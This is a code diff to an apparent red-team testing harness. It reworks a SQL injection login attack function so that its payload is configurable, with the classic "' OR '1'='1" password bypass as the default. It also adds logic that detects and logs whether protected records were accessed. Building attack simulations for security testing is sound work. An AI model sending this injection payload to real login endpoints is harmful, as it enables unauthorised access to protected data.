@@ -13,6 +13,7 @@ except ImportError:
 
 DEFAULT_RED_LOG = Path(__file__).resolve().parent.parent / "logs" / "red.jsonl"
 SCHEMA_VERSION = "1.0.0"
+BLOCKED_STATUS_CODES = {403, 429}
 
 
 def iso_now() -> str:
@@ -45,13 +46,56 @@ def log_red_event(event: str, **fields):
     append_jsonl(resolve_red_log_path(), payload)
 
 
-def attack_sql_injection(base_url: str | None = None) -> dict:
+def _extract_sqli_evidence(response_text: str) -> dict:
+    if not response_text:
+        return {
+            "sqli_bypass": False,
+            "protected_records_accessed": False,
+            "protected_records": None,
+            "records_count": None,
+        }
+    try:
+        payload = json.loads(response_text)
+    except Exception:
+        return {
+            "sqli_bypass": False,
+            "protected_records_accessed": False,
+            "protected_records": None,
+            "records_count": None,
+        }
+    if not isinstance(payload, dict):
+        return {
+            "sqli_bypass": False,
+            "protected_records_accessed": False,
+            "protected_records": None,
+            "records_count": None,
+        }
+    protected_records = payload.get("protected_records")
+    protected_access = bool(payload.get("protected_records_accessed"))
+    if not protected_access and isinstance(protected_records, str):
+        protected_access = protected_records.lower() == "accessible"
+    return {
+        "sqli_bypass": bool(payload.get("sqli_bypass")),
+        "protected_records_accessed": protected_access,
+        "protected_records": protected_records,
+        "records_count": payload.get("records_count"),
+    }
+
+
+def attack_sql_injection(
+    base_url: str | None = None,
+    *,
+    username: str | None = None,
+    password: str | None = None,
+) -> dict:
     base_url = (base_url or os.getenv("BASE_URL", "http://127.0.0.1:5000")).rstrip("/")
     url = f"{base_url}/login"
     request_id = uuid.uuid4().hex
+    payload_username = str(username or os.getenv("RED_SQLI_USERNAME") or "admin")
+    payload_password = str(password or os.getenv("RED_SQLI_PASSWORD") or "' OR '1'='1")
     payload = {
-        "username": "admin",
-        "password": "' OR '1'='1",
+        "username": payload_username,
+        "password": payload_password,
     }
     session_id = resolve_red_session_id()
 
@@ -81,17 +125,50 @@ def attack_sql_injection(base_url: str | None = None) -> dict:
             "error": str(exc),
             "result": "ERROR",
             "attack_blocked": None,
+            "sqli_bypass": False,
+            "protected_records_accessed": False,
+            "protected_records": None,
+            "records_count": None,
         }
         log_red_event("RED_ATTACK_RESULT", **result)
         return result
 
+    evidence = _extract_sqli_evidence(response.text or "")
+    status_code = response.status_code
+    sqli_bypass = bool(evidence.get("sqli_bypass"))
+    protected_access = bool(evidence.get("protected_records_accessed"))
+
+    if status_code in BLOCKED_STATUS_CODES:
+        result_label = "BLOCKED"
+        attack_blocked = True
+    elif status_code is None:
+        result_label = "ERROR"
+        attack_blocked = None
+    elif 200 <= status_code < 300:
+        if sqli_bypass or protected_access:
+            result_label = "SUCCESS"
+            attack_blocked = False
+        else:
+            result_label = "FAILED"
+            attack_blocked = None
+    elif status_code in {400, 401, 404}:
+        result_label = "FAILED"
+        attack_blocked = None
+    else:
+        result_label = "ERROR"
+        attack_blocked = None
+
     result = {
         "request_id": request_id,
-        "status_code": response.status_code,
+        "status_code": status_code,
         "response": response.text,
         "error": "",
-        "result": "BLOCKED" if response.status_code == 401 else "POTENTIALLY_SUCCESSFUL",
-        "attack_blocked": response.status_code == 401,
+        "result": result_label,
+        "attack_blocked": attack_blocked,
+        "sqli_bypass": sqli_bypass,
+        "protected_records_accessed": protected_access,
+        "protected_records": evidence.get("protected_records"),
+        "records_count": evidence.get("records_count"),
     }
     log_red_event("RED_ATTACK_RESULT", **result)
     return result
@@ -101,13 +178,19 @@ def resolve_red_provider() -> str:
     return (os.getenv("RED_PROVIDER", "pentagi") or "pentagi").strip().lower()
 
 
-def run_selected_attack(base_url: str | None = None, provider: str | None = None) -> dict:
+def run_selected_attack(
+    base_url: str | None = None,
+    provider: str | None = None,
+    *,
+    username: str | None = None,
+    password: str | None = None,
+) -> dict:
     selected = (provider or resolve_red_provider()).strip().lower()
     base = (base_url or os.getenv("BASE_URL", "http://127.0.0.1:5000")).rstrip("/")
 
     if selected in {"legacy", "default", "sqli"}:
         log_red_event("RED_PROVIDER_SELECTED", provider="legacy")
-        return attack_sql_injection(base_url=base)
+        return attack_sql_injection(base_url=base, username=username, password=password)
 
     if selected == "pentagi":
         log_red_event("RED_PROVIDER_SELECTED", provider="pentagi")
